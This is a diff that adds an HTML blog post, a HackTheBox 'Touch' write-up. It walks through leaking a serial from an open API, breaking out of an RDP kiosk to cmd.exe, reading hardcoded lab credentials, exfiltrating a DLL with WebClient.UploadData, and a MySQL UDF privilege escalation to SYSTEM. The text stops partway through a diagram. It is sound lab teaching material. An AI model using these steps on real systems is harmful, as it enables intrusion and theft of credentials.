@@ -1,0 +1,690 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; base-uri 'self'; form-action 'self'; object-src 'none'; script-src 'self' https://static.cloudflareinsights.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; font-src 'self' https://fonts.gstatic.com; img-src 'self' data:; connect-src 'self' https://cloudflareinsights.com; worker-src 'self' blob:;">
+<meta name="referrer" content="strict-origin-when-cross-origin">
+<style>.writeup-back-link:hover{transform:translateX(-2px);background:rgba(26,26,24,1)!important;}</style>
+<title>HTB: Touch — S. Markakis</title>
+<meta name="description" content="HackTheBox Touch — a Windows airport check-in kiosk rooted from macOS: leak a device serial from an unauthenticated API to craft the DeviceHub login, break out of the locked-down RDP kiosk through its own crash dialog and a Ctrl+O file picker to a KioskUser shell, read the app's source to harvest a MySQL replica, then finish with a gated MySQL UDF privesc — secure_file_priv=NULL kills the SQL file-drop, but a world-writable plugin_dir lets you stage lib_mysqludf_sys on disk and run sys_eval as the SYSTEM-level mysqld.">
+<meta property="og:title" content="HTB: Touch — S. Markakis">
+<meta property="og:description" content="HackTheBox Touch — a Windows airport check-in kiosk rooted from macOS: leak a device serial from an unauthenticated API to craft the DeviceHub login, break out of the locked-down RDP kiosk through its own crash dialog and a Ctrl+O file picker to a KioskUser shell, read the app's source to harvest a MySQL replica, then finish with a gated MySQL UDF privesc — secure_file_priv=NULL kills the SQL file-drop, but a world-writable plugin_dir lets you stage lib_mysqludf_sys on disk and run sys_eval as the SYSTEM-level mysqld.">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://s-markakis.github.io/writeups/htb-touch.html">
+<meta property="og:image" content="https://s-markakis.github.io/writeups/assets/og/htb-touch.png">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://s-markakis.github.io/writeups/assets/og/htb-touch.png">
+<link rel="canonical" href="https://s-markakis.github.io/writeups/htb-touch.html">
+
+
+
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Barlow+Condensed:wght@700;800&family=Barlow:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../style.css">
+<style>
+  :root {
+    --bg:        #eae8e3;
+    --bg-code:   #dddbd5;
+    --bg-term:   #d4d2cc;
+    --text:      #888880;
+    --text-dark: #1a1a18;
+    --text-mid:  #555550;
+    --border:    #c8c6c0;
+    --tag-bg:    #d8d6d0;
+    --tag-text:  #555550;
+    --accent:    #1a1a18;
+    --t-user:    #4a7c59;
+    --t-host:    #5a6e8a;
+    --t-path:    #7a6040;
+    --t-cmd:     #1a1a18;
+    --t-out:     #666660;
+    --t-yellow:  #8a7030;
+    --t-red:     #8a3030;
+    --t-green:   #3a6a48;
+    --t-comment: #aaa89f;
+    --t-blue:    #3a5a7a;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  html { scroll-behavior: smooth; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Barlow', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  .wrapper {
+    position: relative;
+    z-index: 1;
+    width: 100%;
+    max-width: 780px;
+    margin: 0 auto;
+    padding: 4rem 2rem 8rem;
+  }
+
+  .post-header { margin-bottom: 2.5rem; }
+
+  h1 {
+    font-family: 'Barlow Condensed', sans-serif;
+    font-weight: 800;
+    font-size: 3.2rem;
+    line-height: 1.05;
+    color: var(--text-dark);
+    letter-spacing: -.01em;
+    margin-bottom: 1rem;
+  }
+
+  .post-meta {
+    display: flex;
+    align-items: center;
+    gap: 1rem;
+    font-size: 0.85rem;
+    color: var(--text);
+    flex-wrap: wrap;
+  }
+  .post-meta .date { color: var(--text); }
+
+  .tag {
+    background: var(--tag-bg);
+    color: var(--tag-text);
+    font-size: 0.72rem;
+    font-weight: 600;
+    letter-spacing: .08em;
+    text-transform: uppercase;
+    padding: .2rem .6rem;
+    border-radius: 3px;
+  }
+  .tag-htb  { background: #c8d8c0; color: #2a4a28; }
+  .tag-lin  { background: #d8d0c0; color: #4a3a20; }
+  .tag-win  { background: #c0d0e0; color: #1e3a5a; }
+
+  .divider {
+    border: none;
+    border-top: 1px solid var(--border);
+    margin: 2rem 0;
+  }
+
+  .overview {
+    background: var(--bg-code);
+    border-left: 3px solid var(--text-dark);
+    padding: 1.2rem 1.5rem;
+    margin: 2rem 0;
+    font-size: 0.95rem;
+    line-height: 1.7;
+    color: var(--text-mid);
+  }
+
+  .chain {
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    gap: .4rem;
+    background: var(--bg-code);
+    border: 1px solid var(--border);
+    padding: .9rem 1.2rem;
+    border-radius: 4px;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.74rem;
+    margin: 1.5rem 0 2.5rem;
+    color: var(--text-mid);
+  }
+  .chain-node {
+    background: var(--bg);
+    border: 1px solid var(--border);
+    color: var(--text-dark);
+    padding: .2rem .7rem;
+    border-radius: 3px;
+    font-weight: 500;
+  }
+  .chain-arrow { color: var(--text); }
+
+  h2 {
+    font-family: 'Barlow Condensed', sans-serif;
+    font-weight: 800;
+    font-size: 1.9rem;
+    color: var(--text-dark);
+    margin: 3rem 0 .8rem;
+    letter-spacing: -.01em;
+  }
+
+  h3 {
+    font-family: 'Barlow', sans-serif;
+    font-weight: 600;
+    font-size: 1.1rem;
+    color: var(--text-dark);
+    margin: 2rem 0 .6rem;
+  }
+
+  p { color: var(--text); margin-bottom: 1rem; }
+
+  strong { color: var(--text-dark); font-weight: 600; }
+
+  a { color: var(--text-mid); }
+
+  code {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.82em;
+    background: var(--bg-code);
+    border: 1px solid var(--border);
+    color: var(--text-mid);
+    padding: .1em .4em;
+    border-radius: 3px;
+  }
+
+  .terminal {
+    background: var(--bg-term);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    margin: 1.4rem 0;
+    overflow: hidden;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.8rem;
+    line-height: 1.65;
+  }
+  .term-bar {
+    background: var(--bg-code);
+    border-bottom: 1px solid var(--border);
+    padding: .45rem 1rem;
+    display: flex;
+    align-items: center;
+    gap: .4rem;
+  }
+  .dot { width: 11px; height: 11px; border-radius: 50%; }
+  .dr { background: #c07070; }
+  .dy { background: #b8a050; }
+  .dg { background: #60a070; }
+  .term-label {
+    margin-left: auto;
+    font-size: 0.7rem;
+    color: var(--text);
+    letter-spacing: .05em;
+  }
+  .term-body {
+    padding: 1rem 1.3rem;
+    overflow-x: auto;
+    white-space: pre;
+  }
+
+  .pu  { color: var(--t-user);    font-weight: 700; }
+  .ph  { color: var(--t-host);    font-weight: 700; }
+  .pp  { color: var(--t-path); }
+  .ps  { color: var(--t-comment); }
+  .pd  { color: var(--text-mid); }
+  .pc  { color: var(--t-cmd);     font-weight: 500; }
+  .po  { color: var(--t-out); }
+  .py  { color: var(--t-yellow); }
+  .pr  { color: var(--t-red); }
+  .pg  { color: var(--t-green); }
+  .pb  { color: var(--t-blue); }
+  .pco { color: var(--t-comment); }
+
+  .alert {
+    padding: .9rem 1.2rem;
+    margin: 1.4rem 0;
+    border-left: 3px solid;
+    font-size: 0.92rem;
+    border-radius: 0 4px 4px 0;
+  }
+  .alert-info    { background: #d8dde8; border-color: var(--t-blue);  color: #2a3a5a; }
+  .alert-warn    { background: #e8e0c8; border-color: var(--t-yellow); color: #5a4010; }
+  .alert-success { background: #d0ddd0; border-color: var(--t-green); color: #1a3a20; }
+
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 1.4rem 0;
+    font-size: 0.88rem;
+  }
+  th {
+    text-align: left;
+    padding: .55rem 1rem;
+    font-family: 'Barlow Condensed', sans-serif;
+    font-weight: 700;
+    font-size: 0.8rem;
+    letter-spacing: .08em;
+    text-transform: uppercase;
+    color: var(--text-mid);
+    border-bottom: 2px solid var(--border);
+    background: var(--bg-code);
+  }
+  td {
+    padding: .5rem 1rem;
+    border-bottom: 1px solid var(--border);
+    color: var(--text);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.78rem;
+  }
+  tr:hover td { background: var(--bg-code); }
+
+  ul, ol { padding-left: 1.5rem; margin-bottom: 1rem; }
+  li { color: var(--text); margin-bottom: .3rem; }
+
+  .st td:nth-child(1) { color: var(--text-dark); font-weight: 600; }
+  .st td:nth-child(2) { color: var(--text-mid); }
+
+  footer {
+    border-top: 1px solid var(--border);
+    padding: 2rem 3rem;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    font-size: 0.82rem;
+    color: var(--text);
+  }
+  footer a { color: var(--text-mid); text-decoration: none; }
+  footer a:hover { color: var(--text-dark); }
+
+  .back {
+    display: inline-flex;
+    align-items: center;
+    gap: .4rem;
+    font-size: 0.85rem;
+    color: var(--text);
+    text-decoration: none;
+    margin-bottom: 2.5rem;
+    transition: color .15s;
+  }
+  .back:hover { color: var(--text-dark); }
+
+  .screenshot {
+    max-width: 100%;
+    height: auto;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    margin: 1.6rem auto;
+    display: block;
+  }
+  picture { display: block; }
+
+  @media (max-width: 600px) {
+    nav { padding: 1rem 1.2rem; }
+    .wrapper { padding: 2rem 1.2rem 5rem; }
+    h1 { font-size: 2.4rem; }
+  }
+</style>
+<script src="../js/theme.js"></script>
+<style>
+  body.dark {
+    --bg:#0f0f0f; --bg-code:#161616; --bg-term:#161616; --border:#2a2a2a;
+    --text:#959086; --text-dark:#f4f3ef; --text-mid:#d4d2cc;
+    --tag-bg:#1e1e1e; --tag-text:#999690; --accent:#f4f3ef;
+    --t-user:#6a9c79; --t-host:#7a8eaa; --t-path:#9a8060; --t-cmd:#f4f3ef;
+    --t-out:#a6a69c; --t-yellow:#aa9050; --t-red:#aa5050; --t-green:#5a8a68;
+    --t-comment:#7a7870; --t-blue:#5a7a9a;
+  }
+</style>
+<style>
+  .htb-cta{display:flex;gap:.6rem;flex-wrap:wrap;margin:1.5rem 0}
+  .htb-cta.top{margin-top:.4rem}
+  .htb-cta a{flex:1 1 220px;display:flex;align-items:center;gap:.75rem;padding:.75rem .9rem;background:var(--bg-code);border:1px solid var(--border);border-radius:8px;text-decoration:none;color:var(--text-dark);font-family:'Barlow',sans-serif;transition:transform .15s,border-color .15s,background .15s}
+  .htb-cta a:hover{transform:translateY(-2px);border-color:var(--text-dark);background:var(--bg-term)}
+  .htb-cta svg{width:20px;height:20px;flex:none;stroke:var(--text-dark);fill:none;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+  .htb-cta .l-t{display:block;font-family:'Barlow Condensed',sans-serif;font-weight:600;font-size:1.02rem;letter-spacing:.01em;line-height:1.15;color:var(--text-dark)}
+  .htb-cta .l-s{display:block;font-size:.72rem;color:var(--text-mid);line-height:1.25}
+  .htb-cta .l-x{margin-left:auto;color:var(--text-mid);font-size:.95rem}
+</style>
+<script id="sp1r4-jsonld" type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "HTB: Touch",
+  "description": "HackTheBox Touch — a Windows airport check-in kiosk rooted from macOS: leak a device serial from an unauthenticated API to craft the DeviceHub login, break out of the locked-down RDP kiosk through its own crash dialog and a Ctrl+O file picker to a KioskUser shell, read the app's source to harvest a MySQL replica, then finish with a gated MySQL UDF privesc — secure_file_priv=NULL kills the SQL file-drop, but a world-writable plugin_dir lets you stage lib_mysqludf_sys on disk and run sys_eval as the SYSTEM-level mysqld.",
+  "datePublished": "2026-12-01",
+  "dateModified": "2026-12-01",
+  "author": {
+    "@type": "Person",
+    "name": "S. Markakis",
+    "url": "https://s-markakis.github.io/"
+  },
+  "publisher": {
+    "@type": "Person",
+    "name": "S. Markakis",
+    "url": "https://s-markakis.github.io/"
+  },
+  "url": "https://s-markakis.github.io/writeups/htb-touch.html",
+  "image": "https://s-markakis.github.io/writeups/assets/og/htb-touch.png",
+  "keywords": [
+    "htb",
+    "offensive"
+  ],
+  "mainEntityOfPage": {
+    "@type": "WebPage",
+    "@id": "https://s-markakis.github.io/blog.html#htb-touch"
+  },
+  "timeRequired": "PT11M"
+}
+</script>
+</head>
+<body class="has-nav">
+<nav id="site-nav"></nav>
+<a href="../blog.html" class="writeup-back-link" style="position:fixed;top:66px;left:18px;z-index:51;display:inline-flex;align-items:center;gap:8px;padding:8px 14px;background:rgba(26,26,24,0.92);color:#eae8e3;font-family:'Barlow',sans-serif;font-size:12px;font-weight:500;letter-spacing:0.04em;text-decoration:none;border-radius:4px;border:0.5px solid rgba(234,232,227,0.15);backdrop-filter:blur(8px);transition:transform 0.18s,background 0.18s;"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="19" y1="12" x2="5" y2="12"/><polyline points="12 19 5 12 12 5"/></svg>Back to blog</a>
+
+<div class="wrapper">
+
+  <a class="back" href="https://s-markakis.github.io/blog.html">← Back to posts</a>
+
+  <div class="post-header">
+    <h1>HTB: Touch</h1>
+    <div class="post-meta">
+      <span class="date">December 1, 2026</span>
+      <span class="tag tag-htb">HackTheBox</span>
+      <span class="tag tag-win">Windows</span>
+      <span class="tag">Kiosk breakout</span>
+      <span class="tag">MySQL UDF</span>
+      <span>&nbsp;13 min read</span>
+    </div>
+  </div>
+
+  <div class="htb-cta top">
+  <a href="https://app.hackthebox.com/users/332355" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><polygon points="12 2 22 8.5 22 15.5 12 22 2 15.5 2 8.5"/><line x1="12" y1="22" x2="12" y2="15.5"/><polyline points="22 8.5 12 15.5 2 8.5"/></svg>
+    <span><span class="l-t">HackTheBox</span><span class="l-s">My HTB profile &amp; more boxes</span></span>
+    <span class="l-x">↗</span>
+  </a>
+  <a href="https://github.com/s-markakis" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><path d="M9 19c-5 1.5-5-2.5-7-3m14 6v-3.87a3.37 3.37 0 0 0-.94-2.61c3.14-.35 6.44-1.54 6.44-7A5.44 5.44 0 0 0 20 4.77 5.07 5.07 0 0 0 19.91 1S18.73.65 16 2.48a13.38 13.38 0 0 0-7 0C6.27.65 5.09 1 5.09 1A5.07 5.07 0 0 0 5 4.77a5.44 5.44 0 0 0-1.5 3.78c0 5.42 3.3 6.61 6.44 7A3.37 3.37 0 0 0 9 18.13V22"/></svg>
+    <span><span class="l-t">GitHub</span><span class="l-s">Open-source security &amp; automation tools</span></span>
+    <span class="l-x">↗</span>
+  </a>
+</div>
+
+  <hr class="divider">
+
+  <div class="overview">
+    Touch is a Windows machine dressed up as an <strong>airport self-check-in kiosk</strong> — "HTB Airways, Terminal 4, Gate B7". There is no clean service to pop for the foothold; instead you social-engineer the kiosk itself. A device-management portal on <code>:8443</code> leaks a serial you fold into a login, RDP drops you into a locked-down full-screen kiosk, and you escape it through the application's own <strong>crash dialog</strong> — a link to a browser, a <code>Ctrl+O</code> file picker, and <code>cmd.exe</code>. From there the box is a reading exercise: the kiosk's own source code hands you a MySQL replica, and a forgotten maintenance script hands you <strong>MySQL root</strong>. The finish is a textbook UDF privesc with one twist — <code>secure_file_priv=NULL</code> kills the usual SQL file-drop, so you stage the UDF DLL on disk through a <strong>world-writable plugin directory</strong> and run <code>sys_eval</code> as the SYSTEM-level <code>mysqld</code>. Every step ran from an Apple-silicon Mac: <code>sdl-freerdp</code>, <code>ilspycmd</code>, the MySQL CLI, and a small Python reverse-shell catcher (because the macOS firewall quietly drops inbound <code>nc</code>).
+  </div>
+
+  <div class="chain">
+    <span class="chain-node">:8443 /api/status serial</span>
+    <span class="chain-arrow">→</span>
+    <span class="chain-node">DeviceHub login</span>
+    <span class="chain-arrow">→</span>
+    <span class="chain-node">RDP kiosk</span>
+    <span class="chain-arrow">→</span>
+    <span class="chain-node">crash dialog → Ctrl+O → cmd.exe</span>
+    <span class="chain-arrow">→</span>
+    <span class="chain-node">KioskUser (user)</span>
+    <span class="chain-arrow">→</span>
+    <span class="chain-node">app source → MySQL root</span>
+    <span class="chain-arrow">→</span>
+    <span class="chain-node">UDF sys_eval → SYSTEM</span>
+  </div>
+
+  <!-- ══ RECON ══ -->
+  <h2>Reconnaissance</h2>
+
+  <p>A full TCP sweep is a short, pure-Windows list — RPC, RDP, WinRM, and one odd high port. There is no 80/443; the only web surface is <code>8443</code>, which serves a device-management portal called <strong>Nexion DeviceHub</strong> behind a password-only login. RDP (3389) and WinRM (5985) are the shell candidates once we have a credential.</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">nmap / naabu</span>
+    </div>
+    <div class="term-body"><span class="pd">$ </span><span class="pc">nmap -Pn -sC -sV -p- --min-rate 2000 -oA scans/full &lt;IP&gt;</span>
+<span class="po">135/tcp  open  msrpc         Microsoft Windows RPC
+3389/tcp open  ms-wbt-server Microsoft Terminal Services
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (WinRM)
+8443/tcp open  ssl/https     Nexion DeviceHub — login required</span></div>
+  </div>
+
+  <h2>The DeviceHub portal — crafting a login</h2>
+
+  <p>The <code>:8443</code> portal is a thin device-admin panel. Unauthenticated page requests all <code>302</code> back to <code>/login</code>, but the <code>/api/*</code> surface is not uniformly gated — a short fuzz turns up <code>/api/status</code>, which cheerfully returns the kiosk's device identity, serial included.</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">ffuf — the api is leakier than the pages</span>
+    </div>
+    <div class="term-body"><span class="pd">$ </span><span class="pc">ffuf -u https://&lt;IP&gt;:8443/api/FUZZ -w raft-small-words.txt -mc 200 -k</span>
+<span class="po">status                  [Status: 200]</span>
+<span class="pd">$ </span><span class="pc">curl -sk https://&lt;IP&gt;:8443/api/status | jq .</span>
+<span class="po">{ "device": "Nexion DocReader SR-4200", "serial": "NX-SR-2024-0042", "gate": "B7", ... }</span></div>
+  </div>
+
+  <p>The login hint plus that serial pattern is the whole puzzle: fold the device model, year and gate into the house format and you get <code>NX-DH-2024-B7042</code>, which unlocks DeviceHub. Inside, the panel exposes the kiosk operator account used for the station itself — <code>KioskUser</code> / <code>K!0sk2026#</code>. That same credential is what RDP wants.</p>
+
+  <div class="alert alert-info">The device password <code>K!0sk2026#</code> isn't only in the panel — it's baked into the <code>DocReader</code> binary as the scanner's <code>DevicePass</code> and mirrored into a <code>devices</code> table in MySQL. Three copies of the same secret; the kiosk theme is literally "everything shares one password."</div>
+
+  <h2>Into the kiosk over RDP</h2>
+
+  <p>RDP as <code>KioskUser</code> doesn't give a desktop — it gives the kiosk, full-screen and locked down. Pick a language, and you're at a boarding-pass self-service flow: a booking lookup (reference <code>KS7X2M</code>, surname <code>Crawford</code>), a seat map, and a passport scan step driven by the DocReader device.</p>
+
+  <figure style="margin:1.8rem 0;">
+    <picture data-img-optimized="1"><source srcset="assets/htb-touch/kiosk-checkin.webp" type="image/webp"><img src="assets/htb-touch/kiosk-checkin.png" alt="The HTB Airways self-check-in kiosk running full-screen inside an sdl-freerdp window — 'SELF CHECK-IN, touch screen to begin', Terminal 4 / Gate B7 / Kiosk #042." style="display:block;width:100%;height:auto;border-radius:8px;border:1px solid var(--border);" loading="lazy" decoding="async" width="1400" height="1127"></picture>
+    <figcaption style="font-size:.78rem;color:var(--text-mid);text-align:center;margin-top:.5rem;">The kiosk as it greets you over RDP — a locked-down full-screen app, no desktop, no taskbar.</figcaption>
+  </figure>
+
+  <p>The escape lives in the hardware-facing part of the flow. A <strong>Scanner</strong> page lets you power the DocReader on and off. Power it <em>off</em> in the middle of a passport scan and the kiosk can't talk to its device — it throws a native error dialog ("Nexion DocReader SR-4200 has stopped responding") with a helpful <strong>troubleshooting link</strong>.</p>
+
+  <figure style="margin:1.8rem 0;">
+    <picture data-img-optimized="1"><source srcset="assets/htb-touch/docreader-error.webp" type="image/webp"><img src="assets/htb-touch/docreader-error.png" alt="The Nexion DocReader SR-4200 crash dialog on the kiosk — error code SCN-ERR-4092 — with a clickable support URL that opens a real browser." style="display:block;width:100%;height:auto;border-radius:8px;border:1px solid var(--border);" loading="lazy" decoding="async" width="1400" height="1127"></picture>
+    <figcaption style="font-size:.78rem;color:var(--text-mid);text-align:center;margin-top:.5rem;">The crash dialog is the crack in the cage — that support link opens Microsoft Edge <em>outside</em> the kiosk chrome.</figcaption>
+  </figure>
+
+  <h2>Kiosk breakout → a shell</h2>
+
+  <p>Clicking the support link opens Microsoft Edge. A browser is a filesystem UI in disguise: <strong><code>Ctrl+O</code></strong> pops the native Windows <em>Open File</em> dialog, and typing a full path into the filename bar launches that executable directly. Type <code>C:\Windows\System32\cmd.exe</code>, hit Open, and you have a command prompt as <code>KioskUser</code> — outside the kiosk, with the user flag one <code>type</code> away.</p>
+
+  <figure style="margin:1.8rem 0;">
+    <picture data-img-optimized="1"><source srcset="assets/htb-touch/cmd-breakout.webp" type="image/webp"><img src="assets/htb-touch/cmd-breakout.png" alt="Edge open inside the RDP kiosk with a cmd.exe window on top — prompt C:\Users\KioskUser\Downloads width="1400" height="1127" loading="lazy" decoding="async"></picture> — the breakout from kiosk mode to a real shell." style="display:block;width:100%;height:auto;border-radius:8px;border:1px solid var(--border);" loading="lazy" decoding="async">
+    <figcaption style="font-size:.78rem;color:var(--text-mid);text-align:center;margin-top:.5rem;">Out of the cage: a <code>cmd.exe</code> prompt as <code>KioskUser</code>, launched through the browser's file picker.</figcaption>
+  </figure>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">user.txt</span>
+    </div>
+    <div class="term-body"><span class="pd">C:\Users\KioskUser&gt; </span><span class="pc">type Desktop\user.txt</span>
+<span class="po">6613fcf6cfe8d1153ba8cb9c24af2e59</span></div>
+  </div>
+
+  <div class="alert alert-warn"><strong>macOS aside — the catcher.</strong> Driving a GUI kiosk over <code>sdl-freerdp</code> is miserable: clipboard sync Mac→Windows is unreliable (<code>Ctrl+V</code> pastes the <em>stale</em> Windows clipboard), so I typed the download cradle in with an AppleScript key-code sender. Then the reverse shell wouldn't land — even though the target clearly fetched the payload over HTTP. Cause: the <strong>macOS application firewall silently drops inbound to <code>nc</code></strong>. The fix is to catch under the <em>same</em> binary the firewall already trusts — <code>python3</code> (the delivery <code>http.server</code> was on <code>:8000</code>, already allowed). A ten-line <code>select()</code> socket bridge in a tmux window, and the SYSTEM-less shell connects on the first try.</div>
+
+  <h2>Reading the app — a replica and a dead end</h2>
+
+  <p>Three vendor folders under <code>C:\Program Files</code> tell the whole story: <code>HTB Airways\Kiosk</code> (the Node/TypeScript kiosk + its backend), <code>Nexion Systems\DocReader</code> (the .NET service behind <code>:8443</code>), and <code>Nexion Systems\Printer</code>. The kiosk backend's <code>database/index.ts</code> ships a hardcoded fallback DB config:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">Kiosk\...\database\index.ts</span>
+    </div>
+    <div class="term-body"><span class="po">const defaults = { host: </span><span class="pg">"127.0.0.1"</span><span class="po">, port: </span><span class="py">3306</span><span class="po">, user: </span><span class="pg">"kiosk_app"</span><span class="po">,
+  password: </span><span class="pg">"K!0sk_R3pl1ca#DB"</span><span class="po">, database: </span><span class="pg">"htb_airways"</span><span class="po"> };</span></div>
+  </div>
+
+  <p>MySQL is local-only on <code>127.0.0.1:3306</code> and running — but <code>kiosk_app</code> holds only <code>ALL PRIVILEGES ON htb_airways.*</code>, no global <code>FILE</code>, no <code>mysql.*</code>. The database name is the tell: <code>K!0sk_R3pl1ca</code>. This box is a <strong>replica</strong> — a <code>db-sync-replica.ps1</code> pulls data down from a central <code>dcs-master-01.htbairways.internal</code>, and the staff/booking tables are seeded, decorative. The app account is a read/write dead end for privesc.</p>
+
+  <p>Decompiling the .NET DocReader (<code>ilspycmd</code> on macOS — point <code>DOTNET_ROOT</code> at Homebrew's <code>libexec</code>) surfaces a <em>second</em> DB account (<code>nexion_app</code> / <code>Nx!0n_D3v1c3s#DB</code> on <code>nexion_devices</code>) and a lot of inviting-looking machinery — <code>LoadPlugins()</code> from a <code>plugins\</code> folder, a <code>CreateProcessAsUser</code> / <code>DuplicateTokenEx</code> token-stealer. All red herrings: the service runs as <code>KioskUser</code>, so none of it crosses a privilege boundary. The real lever is simpler and sitting in <code>ProgramData</code>.</p>
+
+  <div class="alert alert-info">Exfiltrating the DLL to decompile it: push it with <code>(New-Object Net.WebClient).UploadData($url,$bytes)</code> — raw POST body. <code>UploadFile</code> wraps the bytes in a multipart form and corrupts the PE (the decompiler reports <em>BadImageFormat</em>). And <code>ilspycmd</code> chokes parsing the app's <code>*.deps.json</code> — copy the DLL to an empty directory without it first.</div>
+
+  <h2>Root hiding in a maintenance script</h2>
+
+  <p><code>C:\ProgramData\HTB Airways\</code> holds the sync tooling — and one of the files isn't locked down to its owner. A scheduled "refresh the demo dates" helper runs a <code>.sql</code> as root, with the password inline:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">C:\ProgramData\HTB Airways\refresh-dates.bat</span>
+    </div>
+    <div class="term-body"><span class="pco">@echo off</span>
+<span class="po">C:\MySQL\bin\mysql.exe -u root -p</span><span class="pr">HTB@irw4ys_DB!2026</span><span class="po"> &lt; "C:\ProgramData\HTB Airways\refresh-dates.sql" 2&gt;nul</span></div>
+  </div>
+
+  <p>That account is the real MySQL <code>root@localhost</code> — <code>FILE</code>, <code>SUPER</code>, <code>GRANT OPTION</code>, the lot. And <code>mysqld</code> is a Windows service running as <strong><code>LocalSystem</code></strong>. Anything we can make that server execute on the OS runs as SYSTEM.</p>
+
+  <h2>Privilege escalation — a gated MySQL UDF</h2>
+
+  <p>The classic path from "MySQL root running as SYSTEM" to a shell is a <strong>User-Defined Function</strong>: load a helper DLL that exports <code>sys_exec</code>/<code>sys_eval</code>, then call it. The usual way to get that DLL onto disk is <code>SELECT ... INTO DUMPFILE</code> into the plugin directory — and here that's blocked:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">the SQL file-write is walled off</span>
+    </div>
+    <div class="term-body"><span class="pd">PS&gt; </span><span class="pc">mysql.exe -u root -pHTB@irw4ys_DB!2026 -e "SELECT @@plugin_dir, @@secure_file_priv;"</span>
+<span class="po">plugin_dir         C:\MySQL\lib\plugin\
+secure_file_priv   </span><span class="pr">NULL</span></div>
+  </div>
+
+  <p><code>secure_file_priv=NULL</code> disables <em>all</em> of MySQL's own file I/O — <code>LOAD_FILE</code>, <code>INTO OUTFILE</code>, <code>INTO DUMPFILE</code> — regardless of the <code>FILE</code> grant. The key realisation: <strong>that setting only governs MySQL's SQL-level file functions. It says nothing about writing to disk through the OS.</strong> And on this box, the plugin directory is wide open — the whole non-protected <code>C:\</code> tree grants <code>Authenticated Users</code> Modify, inherited:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">icacls — the plugin dir is writable by us</span>
+    </div>
+    <div class="term-body"><span class="pd">C:\&gt; </span><span class="pc">icacls C:\MySQL\lib\plugin</span>
+<span class="po">C:\MySQL\lib\plugin  BUILTIN\Administrators:(I)(F)
+                     NT AUTHORITY\SYSTEM:(I)(F)
+                     BUILTIN\Users:(I)(RX)
+                     NT AUTHORITY\Authenticated Users:(I)</span><span class="pr">(M)</span><span class="po">   &lt;-- Modify</span></div>
+  </div>
+
+  <figure style="margin:1.8rem 0;">
+    <svg viewBox="0 0 760 290" width="100%" role="img" aria-label="Diagram: the SQL INTO DUMPFILE path into the plugin directory is blocked by secure_file_priv=NULL, but a direct OS file write into the same world-writable plugin directory is allowed, so the UDF DLL lands and sys_eval runs as SYSTEM." style="font-family:'JetBrains Mono',monospace;font-size:12.5px;">
+      <!-- MySQL box -->
+      <rect x="14" y="24" width="150" height="86" rx="8" fill="var(--bg-code)" stroke="var(--text-dark)" stroke-width="1.5"/>
+      <text x="89" y="56" text-anchor="middle" fill="var(--text-dark)" font-weight="700">MySQL root</text>
+      <text x="89" y="76" text-anchor="middle" fill="var(--text-mid)">INTO DUMPFILE</text>
+      <text x="89" y="94" text-anchor="middle" fill="var(--text-mid)">(SQL write)</text>
+      <!-- OS write box -->
+      <rect x="14" y="180" width="150" height="86" rx="8" fill="var(--bg-code)" stroke="var(--text-dark)" stroke-width="1.5"/>
+      <text x="89" y="212" text-anchor="middle" fill="var(--text-dark)" font-weight="700">KioskUser shell</text>
+      <text x="89" y="232" text-anchor="middle" fill="var(--text-mid)">Invoke-WebRequest</text>
+      <text x="89" y="250" text-anchor="middle" fill="var(--text-mid)">(OS write)</text>
+      <!-- plugin dir -->
+      <rect x="470" y="96" width="180" height="98" rx="8" fill="var(--bg-term)" stroke="var(--text-dark)" stroke-width="1.5"/>
+      <text x="560" y="128" text-anchor="middle" fill="var(--text-dark)" font-weight="700">plugin_dir</text>
+      <text x="560" y="148" text-anchor="middle" fill="var(--text-mid)">C:\MySQL\lib\plugin</text>
+      <text x="560" y="170" text-anchor="middle" fill="var(--text-mid)">Auth. Users: (M)</text>
+      <!-- SYSTEM -->
